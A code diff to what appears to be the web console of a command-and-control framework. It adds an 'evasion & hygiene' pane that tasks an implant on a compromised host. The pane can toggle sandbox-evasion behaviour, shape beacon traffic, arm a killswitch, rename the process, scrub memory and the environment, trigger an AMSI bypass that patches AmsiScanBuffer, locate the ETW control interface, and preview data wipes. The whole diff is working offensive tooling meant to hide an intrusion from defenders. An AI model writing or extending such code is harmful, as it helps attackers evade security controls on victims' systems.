@@ -4039,6 +4039,127 @@ function tasksPanel(rows, draw) {
       out));
 }
 
+// Evasion & hygiene, from the host page.
+//
+// Every control here sends exactly the keys it names -- the implant's
+// setters only apply keys that are present (is_some checks), so a
+// posture toggle buttons one key, the schedule apply sends only the
+// base seconds it was given, and the shaping apply only the mode.
+// The checkboxes show what apply WILL send, not what the host has
+// now: read the posture report first.  Three acts are confirm-gated:
+// arming the killswitch (the beacon stops itself when a trigger
+// appears), disarming it (removing the safety), and the AMSI bypass
+// (on Windows it patches AmsiScanBuffer in the beacon's own process;
+// elsewhere it only reports not-applicable).  The ETW answer is
+// honestly smaller: it locates NtTraceControl and patches nothing.
+// The wipe controls stop at survey/verify/dry-run preview -- a real
+// wipe.run stays on the command page where its arguments are typed.
+
+function stEvadePane(agentId) {
+  const out = el("pre", { class: "out", style: "display:none;max-height:340px;overflow:auto" });
+  const status = el("span", { class: "sub" },
+    "posture, schedule, shaping, killswitch, hygiene and the wipe survey — read the posture report before touching a toggle");
+  const silenceBox = el("input", { type: "checkbox" });
+  const slowBox = el("input", { type: "checkbox" });
+  slowBox.checked = true;
+  const baseIn = el("input", { placeholder: "base sleep seconds" });
+  const shapeSel = el("select", {},
+    ["off", "random", "fixed"].map((m) => el("option", { value: m }, m)));
+  const ksFileIn = el("input", { placeholder: "killswitch file trigger" });
+  const ksMarkerIn = el("input", { placeholder: "killswitch marker trigger" });
+  const wipeMemBox = el("input", { type: "checkbox" });
+  wipeMemBox.checked = true;
+  const nameIn = el("input", { placeholder: "process name" });
+  const cleanEnvBox = el("input", { type: "checkbox" });
+  const dryBox = el("input", { type: "checkbox" });
+  dryBox.checked = true;
+  async function ask(kind, args, label) {
+    out.style.display = "block";
+    out.textContent = "asking " + label + "…";
+    try {
+      const r = await stTask(agentId, kind, args || {});
+      out.textContent = label + " · task " + r.tid + "\n" + (r.text || r.err || "(empty)");
+      status.textContent = label + " " + (r.text ? "done" : "failed (" + r.state + ")");
+    } catch (e) { out.textContent = "error: " + e.message; status.textContent = label + " failed"; }
+  }
+  function say(text) {
+    out.style.display = "block";
+    out.textContent = text;
+  }
+  function armKillswitch() {
+    const args = {};
+    const file = ksFileIn.value.trim();
+    const marker = ksMarkerIn.value.trim();
+    if (file) args.file = file;
+    if (marker) args.marker = marker;
+    if (!args.file && !args.marker) { say("name a file or marker trigger first"); return; }
+    confirmBox("arm killswitch",
+      "Arm the killswitch on this host? When a trigger appears the beacon stops itself — file: " + (args.file || "—") + ", marker: " + (args.marker || "—") + ". It will send:\n\n"
+      + JSON.stringify({ id: agentId, kind: "evade.killswitch", args }, null, 2),
+      () => ask("evade.killswitch", args, "arm killswitch"));
+  }
+  function disarmKillswitch() {
+    confirmBox("disarm killswitch",
+      "Disarm the killswitch on this host? Nothing will stop the beacon on a trigger any more. It will send:\n\n"
+      + JSON.stringify({ id: agentId, kind: "evade.killswitch", args: { clear: true } }, null, 2),
+      () => ask("evade.killswitch", { clear: true }, "disarm killswitch"));
+  }
+  function amsiBypass() {
+    confirmBox("amsi bypass",
+      "Run the AMSI bypass on this host? On Windows this patches AmsiScanBuffer inside the beacon's own process; on any other platform it only reports that it does not apply. It will send evasion.amsi with no arguments.",
+      () => ask("evasion.amsi", {}, "amsi bypass"));
+  }
+  return panel("evasion & hygiene",
+    el("div", { class: "body" },
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        el("button", { class: "btn", onclick: () => ask("evade.report", {}, "posture report") }, "posture report"),
+        el("label", { class: "sub" }, silenceBox, " silence on sandbox"),
+        el("button", { class: "btn", onclick: () => ask("evade.posture", { silence_on_sandbox: silenceBox.checked }, "apply posture") }, "apply posture"),
+        el("label", { class: "sub" }, slowBox, " slow on sandbox"),
+        el("button", { class: "btn", onclick: () => ask("evade.posture", { slow_on_sandbox: slowBox.checked }, "apply posture") }, "apply posture")),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        baseIn,
+        el("button", { class: "btn", onclick: () => {
+          const n = Number.parseInt(baseIn.value.trim(), 10);
+          if (!Number.isFinite(n) || n < 1) { say("base sleep seconds must be a whole number of at least 1"); return; }
+          ask("evade.profile", { base: n }, "apply schedule");
+        } }, "apply schedule"),
+        shapeSel,
+        el("button", { class: "btn", onclick: () => ask("evade.shape", { mode: shapeSel.value }, "apply shaping") }, "apply shaping")),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        ksFileIn, ksMarkerIn,
+        el("button", { class: "btn danger", onclick: armKillswitch }, "arm killswitch"),
+        el("button", { class: "btn danger", onclick: disarmKillswitch }, "disarm killswitch")),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        el("label", { class: "sub" }, wipeMemBox, " wipe idle buffers"),
+        el("button", { class: "btn", onclick: () => ask("hygiene.memory", { wipe: wipeMemBox.checked }, "scrub memory") }, "scrub memory"),
+        nameIn,
+        el("button", { class: "btn", onclick: () => {
+          const name = nameIn.value.trim();
+          if (!name) { say("name the process first"); return; }
+          ask("hygiene.process", { name }, "rename process");
+        } }, "rename process"),
+        el("label", { class: "sub" }, cleanEnvBox, " clean env"),
+        el("button", { class: "btn", onclick: () => {
+          if (!cleanEnvBox.checked) { say("tick clean env first"); return; }
+          ask("hygiene.process", { clean_env: true }, "clean environment");
+        } }, "clean environment")),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        el("button", { class: "btn danger", onclick: amsiBypass }, "amsi bypass"),
+        el("button", { class: "btn", onclick: () => ask("evasion.etw", {}, "etw locate") }, "etw locate"),
+        el("button", { class: "btn", onclick: () => ask("wipe.survey", {}, "wipe survey") }, "wipe survey"),
+        el("button", { class: "btn", onclick: () => ask("wipe.verify", {}, "wipe verify") }, "wipe verify"),
+        el("label", { class: "sub" }, dryBox, " dry run"),
+        el("button", { class: "btn", onclick: () => {
+          if (!dryBox.checked) { say("a real wipe.run is typed on the Tasks page, not clicked here — tick dry run for the preview"); return; }
+          ask("wipe.run", { dry_run: true }, "wipe preview");
+        } }, "wipe preview")),
+      el("div", { class: "row", style: "margin-bottom:6px" },
+        el("span", { class: "sub" },
+          "the ETW answer locates the control interface only — it patches nothing; shaping size/pad/reorder and the schedule factors beyond base are set from the command page")),
+      status, out));
+}
+
 // Loot: what the team server's artifact store holds.  Every send rides the
 // catalogue's `artifact` command; name/agent/path ride along even when an
 // rpc does not need them, because the catalogue declares them for the
@@ -4928,7 +5049,8 @@ VIEWS.agent = (view) => {
       stReconPane(agentId),
       stRemotePane(agentId),
       stPersistPane(agentId),
-      stAiPane(agentId));
+      stAiPane(agentId),
+      stEvadePane(agentId));
 
     const verbs = el("div", { class: "grid2", style: "margin-top:12px" },
       actionPanel("sleep", cmdForm("sleep", { rpc: "agents.sleep", prefill: { agent: agentId }, after: () => draw(agentId) })),
